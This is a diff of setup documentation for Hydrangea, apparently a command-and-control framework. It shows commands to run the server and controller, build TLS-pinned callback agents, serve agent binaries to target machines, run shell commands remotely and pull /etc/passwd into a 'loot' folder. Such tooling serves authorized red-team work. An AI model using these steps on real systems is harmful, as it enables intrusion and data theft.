@@ -1,202 +1,219 @@
-# Hydrangea C2 — Installation & Deployment
+# Installation & Deployment
 
-## Prerequisites
+## Requirements
 
 | Component | Requirement |
 |---|---|
 | Server & Controller | Python **3.10+**, [Poetry](https://python-poetry.org/) |
 | Go agent (manual build) | Go **1.23+** |
-| Go agent (cross-compile) | [Nix](https://nixos.org/) |
-| TLS auto-cert | `openssl` in `PATH` |
+| Go agent (Nix cross-compile) | [Nix](https://nixos.org/) with flakes enabled |
+| TLS auto-cert generation | `openssl` in `PATH` |
 
-### Install Python dependencies
+---
 
-Run once from the project root after cloning:
+## Install
+
+Clone the repository and install Python dependencies once from the project root:
 
 ```bash
 poetry install
 ```
 
-This creates an isolated virtualenv and installs `rich`, `prompt_toolkit`, and the dev linter `ruff`.
+This creates an isolated virtualenv and installs `rich`, `prompt_toolkit`, and the dev linter `ruff`. The `hydrangea-server` and `hydrangea-ctl` entry points are registered automatically.
 
 ---
 
-## 1) Server and Controller on Different Machines
+## Server
 
-### 1.1 Start the server on Host A
+### Port model
 
-```bash
-# Plain TCP, single port
-poetry run hydrangea-server --host 0.0.0.0 --ports 9000 \
-  --storage ./server_storage \
-  --auth-token supersecret
+The server exposes two distinct port types:
 
-# Multiple ports
-poetry run hydrangea-server --host 0.0.0.0 --ports 9000 9001 \
-  --storage ./server_storage \
-  --auth-token supersecret
+- **Admin port** (`--admin-port`) — the controller connects here. Authenticated with `--admin-token`. Rejects any connection that is not a controller frame.
+- **Agent ports** (`--ports`) — agents/beacons connect here. Authenticated with `--agent-token`. Rejects any connection that is not an agent frame.
 
-# With TLS — auto-generates a self-signed cert via openssl
-poetry run hydrangea-server --host 0.0.0.0 --ports 9000 \
-  --auth-token supersecret --tls-auto
+These ports are strictly separated. Connecting an agent to the admin port, or the controller to an agent port, produces an immediate rejection and a logged warning.
 
-# With TLS — bring your own cert/key
-poetry run hydrangea-server --host 0.0.0.0 --ports 9000 \
-  --auth-token supersecret --tls-cert server.crt --tls-key server.key
-```
-
-When TLS is enabled the server prints a SHA-256 fingerprint at startup — copy it for use with the controller and agents.
-
-**Notes**
-- `--host 0.0.0.0` binds to all interfaces so both controller and clients can reach it.
-- Files pulled from clients land under `server_storage/<client_id>/` unless you pass an absolute `--dest`.
-- Both controller and client connections are accepted on the same port(s).
-
-### 1.2 Start the controller on Host B
+### Starting the server
 
 ```bash
-# Plain TCP
-poetry run hydrangea-ctl --host <SERVER_IP> --port 9000 --auth-token supersecret
+# Minimal
+poetry run hydrangea-server \
+  --admin-port 9000 --ports 9001 \
+  --admin-token <ctl-secret> \
+  --agent-token <beacon-secret>
 
-# With TLS + fingerprint pinning (fingerprint from the server startup banner)
-poetry run hydrangea-ctl --host <SERVER_IP> --port 9000 --auth-token supersecret \
-  --tls --tls-fingerprint <hex>
+# Multiple agent ports and multiple agent tokens
+poetry run hydrangea-server \
+  --admin-port 9000 --ports 9001 9002 \
+  --admin-token <ctl-secret> \
+  --agent-token team-a --agent-token team-b \
+  --storage ./loot
 
-# UI flags
-poetry run hydrangea-ctl --host <SERVER_IP> --port 9000 --auth-token supersecret \
-  --no-banner --no-color
+# No agent tokens at startup — configure them at runtime from the controller
+poetry run hydrangea-server \
+  --admin-port 9000 --ports 9001 \
+  --admin-token <ctl-secret>
 ```
 
-The controller validates connectivity and the auth token before entering the REPL.
+`--agent-token` is repeatable. Each value is added to the global token set. Agent tokens can also be added, scoped to individual ports, or removed at runtime from the controller REPL without restarting the server.
 
-Once inside, list connected clients and send orders:
-
-```
->> clients
->> use laptop1
->> list --path /var/log
->> exec --command "uname -a" --shell
->> session
-```
-
-> Replace `<SERVER_IP>` with Host A's reachable IP or DNS name (e.g. `10.0.0.5`).
-
-### 1.3 Connect a client to the server
+### TLS
 
 ```bash
-# Plain TCP
-./hydrangea-client --server <SERVER_IP> --port 9000 \
-  --auth-token supersecret --client-id laptop1
+# Auto-generate a self-signed cert (requires openssl in PATH)
+poetry run hydrangea-server \
+  --admin-port 9000 --ports 9001 \
+  --admin-token <ctl-secret> --agent-token <beacon-secret> \
+  --tls-auto
+
+# Use an existing certificate
+poetry run hydrangea-server \
+  --admin-port 9000 --ports 9001 \
+  --admin-token <ctl-secret> --agent-token <beacon-secret> \
+  --tls-cert server.crt --tls-key server.key
+```
+
+When TLS is enabled, the server prints the cert's SHA-256 fingerprint at startup. Copy it to use with `--tls-fingerprint` on the controller and `--build-tls-fingerprint` when compiling agents.
+
+### Server flags reference
+
+| Flag | Default | Description |
+|---|---|---|
+| `--host` | `0.0.0.0` | Bind address |
+| `--admin-port` | *(required)* | Port for controller connections |
+| `--ports` | *(required)* | Port(s) for agent connections (space-separated) |
+| `--admin-token` | *(required)* | Auth token for the controller |
+| `--agent-token` | *(repeatable)* | Auth token(s) for agents |
+| `--storage` | `./server_storage` | Directory for files received from agents |
+| `--tls-auto` | off | Generate a self-signed cert via `openssl` |
+| `--tls-cert` | — | Path to an existing TLS certificate |
+| `--tls-key` | — | Path to the matching private key |
+
+---
+
+## Controller
+
+```bash
+# Local server
+poetry run hydrangea-ctl --port 9000 --auth-token <ctl-secret>
+
+# Remote server
+poetry run hydrangea-ctl --host 10.0.0.1 --port 9000 --auth-token <ctl-secret>
 
 # With TLS + fingerprint pinning
-./hydrangea-client --server <SERVER_IP> --port 9000 \
-  --auth-token supersecret --client-id laptop1 \
+poetry run hydrangea-ctl --port 9000 --auth-token <ctl-secret> \
+  --tls --tls-fingerprint <hex-from-server-banner>
+
+# UI flags
+poetry run hydrangea-ctl --port 9000 --auth-token <ctl-secret> \
+  --no-color --no-banner
+```
+
+The controller probes the server with a `clients` request before entering the REPL. If the server is unreachable or the token is rejected it exits immediately. The REPL history is persisted to `~/.hydrangea_history`.
+
+### Controller flags reference
+
+| Flag | Default | Description |
+|---|---|---|
+| `--host` | `127.0.0.1` | Server address |
+| `--port` | *(required)* | Server admin port |
+| `--auth-token` | *(required)* | Admin auth token |
+| `--tls` | off | Connect over TLS |
+| `--tls-fingerprint` | — | Pin server cert SHA-256 (implies `--tls`) |
+| `--no-color` | off | Disable ANSI colors |
+| `--no-banner` | off | Hide the ASCII banner |
+
+---
+
+## Agent
+
+See [Agents](agents.md) for a full guide on building and deploying agents.
+
+Quick reference for running a pre-built agent:
+
+```bash
+# Plain TCP
+./hydrangea-client \
+  --server 10.0.0.1 --port 9001 \
+  --auth-token <beacon-secret> --client-id target-1
+
+# With TLS fingerprint pinning
+./hydrangea-client \
+  --server 10.0.0.1 --port 9001 \
+  --auth-token <beacon-secret> --client-id target-1 \
   --tls --tls-fingerprint <hex>
 ```
 
-Once connected, `clients` in the REPL will show `laptop1` and you can target it.
-
-**Firewall checklist**
-- Allow inbound TCP on the server port(s) (e.g. 9000) on Host A.
-- Both Host B (controller) and client machines must be able to reach `<SERVER_IP>:9000`.
+Note that `--port` must point to an **agent port** (one listed under `--ports` on the server), not the admin port.
 
 ---
 
-## 2) Server and Controller on the Same Machine
+## Complete Setup Example
 
-Convenient for local labs or a single jump box.
-
-### 2.1 Start the server
-
-```bash
-poetry run hydrangea-server --host 127.0.0.1 --ports 9000 \
-  --storage ./server_storage \
-  --auth-token supersecret
-```
-
-Use `--host 0.0.0.0` instead if remote clients also need to reach this server.
-
-### 2.2 Start the controller
-
-```bash
-# Connect and open the REPL
-poetry run hydrangea-ctl --port 9000 --auth-token supersecret
-
-# Or let the controller auto-start a server instance for you
-poetry run hydrangea-ctl --port 9000 --auth-token supersecret --start-srv
-```
-
-`--start-srv` spawns `hydrangea-server` in the background with the same host/port/token, then immediately opens the REPL — useful for single-machine labs.
-
-### 2.3 Connect a client
-
-```bash
-# Same-box client
-./hydrangea-client --server 127.0.0.1 --port 9000 \
-  --auth-token supersecret --client-id labvm
-
-# Remote client pointing at this box
-./hydrangea-client --server <THIS_BOX_IP> --port 9000 \
-  --auth-token supersecret --client-id remote1
-```
-
----
-
-## 3) Quick Full Example (same machine, plain TCP)
+Three terminals, same machine, plain TCP:
 
 ```bash
 # Terminal 1 — server
-poetry run hydrangea-server --host 0.0.0.0 --ports 9000 \
-  --storage ./loot --auth-token s3cr3t
+poetry run hydrangea-server \
+  --admin-port 9000 --ports 9001 \
+  --admin-token ctl-secret --agent-token beacon-secret \
+  --storage ./loot
 
 # Terminal 2 — controller
-poetry run hydrangea-ctl --port 9000 --auth-token s3cr3t
+poetry run hydrangea-ctl --port 9000 --auth-token ctl-secret
 
-# Terminal 3 — agent (after building it)
-./hydrangea-client --server 127.0.0.1 --port 9000 \
-  --auth-token s3cr3t --client-id testbox
+# Terminal 3 — agent (after building)
+./hydrangea-client --server 127.0.0.1 --port 9001 \
+  --auth-token beacon-secret --client-id testbox
 ```
 
 Then in the REPL:
 
 ```
->> clients
-  testbox
-
->> use testbox
->> session
->> list --path /tmp
->> exec --command "id" --shell
->> pull --src /etc/passwd --dest passwd.txt
+hydrangea ❯  clients
+hydrangea ❯  use testbox
+hydrangea ❯  session
+hydrangea ❯  exec --command "id" --shell
+hydrangea ❯  pull --src /etc/passwd --dest passwd.txt
 ```
 
 ---
 
-## 4) Full Example with TLS
+## Complete Setup Example with TLS
 
 ```bash
-# Terminal 1 — server (generates hydrangea.crt / hydrangea.key on first run)
-poetry run hydrangea-server --host 0.0.0.0 --ports 9000 \
-  --auth-token s3cr3t --tls-auto
-# Server prints:  Fingerprint  a1b2c3d4...
+# Terminal 1 — server (generates hydrangea.crt + hydrangea.key on first run)
+poetry run hydrangea-server \
+  --admin-port 9000 --ports 9001 \
+  --admin-token ctl-secret --agent-token beacon-secret \
+  --tls-auto
+# Prints: Fingerprint  a1b2c3d4e5f6...
 
-# Terminal 2 — controller (pin the fingerprint)
-poetry run hydrangea-ctl --port 9000 --auth-token s3cr3t \
-  --tls --tls-fingerprint a1b2c3d4...
+# Terminal 2 — controller
+poetry run hydrangea-ctl --port 9000 --auth-token ctl-secret \
+  --tls --tls-fingerprint a1b2c3d4e5f6...
 
 # Build a TLS-pinned agent from the REPL
->> build-client --server-host 10.0.0.5 --server-port 9000 \
-     --build-auth-token s3cr3t \
-     --build-tls --build-tls-fingerprint a1b2c3d4...
-```
+hydrangea ❯  build-client \
+  --server-host 10.0.0.1 --server-port 9001 \
+  --build-auth-token beacon-secret \
+  --build-tls --build-tls-fingerprint a1b2c3d4e5f6...
 
-The generated agent connects over TLS and rejects any certificate that doesn't match the pinned fingerprint.
+# Serve the agent binary for retrieval on target
+hydrangea ❯  serve-files --path ./dist
+  http://10.0.0.1:8888/
+
+# On the target machine
+./hydrangea-client-linux-amd64
+# (TLS and fingerprint are baked in — no flags needed)
+```
 
 ---
 
-## 5) Running the Server as a systemd Service
+## Running the Server as a systemd Service
 
-Create `/etc/systemd/system/hydrangea-server.service`, replacing paths and token:
+Create `/etc/systemd/system/hydrangea-server.service`, replacing paths and tokens:
 
 ```ini
 [Unit]
@@ -208,9 +225,12 @@ Wants=network-online.target
 Type=simple
 WorkingDirectory=/opt/hydrangea
 ExecStart=/opt/hydrangea/.venv/bin/hydrangea-server \
-  --host 0.0.0.0 --ports 9000 \
-  --storage /opt/hydrangea/server_storage \
-  --auth-token supersecret
+  --host 0.0.0.0 \
+  --admin-port 9000 \
+  --ports 9001 \
+  --admin-token ctl-secret \
+  --agent-token beacon-secret \
+  --storage /opt/hydrangea/server_storage
 Restart=on-failure
 RestartSec=2s
 User=hydrangea
@@ -221,7 +241,7 @@ NoNewPrivileges=true
 WantedBy=multi-user.target
 ```
 
-> The Poetry virtualenv binary is at `.venv/bin/hydrangea-server` when `poetry install` is run with `POETRY_VIRTUALENVS_IN_PROJECT=true`, or find the path with `poetry run which hydrangea-server`.
+> Find the virtualenv binary path with `poetry run which hydrangea-server`, or set `POETRY_VIRTUALENVS_IN_PROJECT=true` before running `poetry install` to keep it at `.venv/bin/`.
 
 ```bash
 sudo systemctl daemon-reload
@@ -233,10 +253,26 @@ journalctl -u hydrangea-server -f
 
 ## Troubleshooting
 
-* **`unknown_target` from the controller** — the client ID isn't connected (or there's a typo). Run `clients` to see the exact registered ID.
-* **`list` returns no output** — by default `list` waits and renders; if the client is slow, pass `--timeout 30` to extend the wait.
-* **`exec` timeout** — the default is 30 s; pass `--timeout <sec>` for long-running commands.
-* **Pulled file not where expected** — relative `--dest` stores under `server_storage/<client_id>/`; use an absolute path to force an exact server-side location.
-* **Clients can't connect** — verify `--host 0.0.0.0` on the server, firewall rules on the server port, and that the auth token matches exactly on all three components.
-* **TLS fingerprint mismatch** — copy the fingerprint directly from the server startup banner; both `aabbcc…` and `AA:BB:CC:…` formats are accepted.
-* **`openssl` not found** — install `openssl` or provide `--tls-cert`/`--tls-key` instead of `--tls-auto`.
+**`auth_failed` from the controller**
+The admin token doesn't match. Verify `--auth-token` on the controller matches `--admin-token` on the server.
+
+**`auth_failed` from an agent**
+The agent token doesn't match any accepted token for that port. Verify `--auth-token` on the agent matches an `--agent-token` value on the server (or a port-exclusive token if the port is in exclusive mode).
+
+**`wrong_port`**
+The connection arrived on the wrong port type — agent connecting to the admin port, or controller connecting to an agent port. Verify port assignments.
+
+**`unknown_target`**
+The target `client_id` is not connected. Run `clients` to see exactly which IDs are registered.
+
+**TLS fingerprint mismatch**
+Copy the fingerprint directly from the server startup banner. Both `aabbcc…` (plain hex) and `AA:BB:CC:…` (colon-separated) formats are accepted.
+
+**`openssl` not found**
+Install `openssl` or provide `--tls-cert`/`--tls-key` with an existing certificate instead of using `--tls-auto`.
+
+**Agents can't connect**
+Check that `--host 0.0.0.0` is set on the server (not `127.0.0.1`), that the firewall allows inbound TCP on the agent ports, and that the agent is pointing to an agent port (not the admin port).
+
+**Pulled file not where expected**
+A relative `--dest` stores under `server_storage/<client_id>/`. Use an absolute path to write the file to an exact location on the server host.
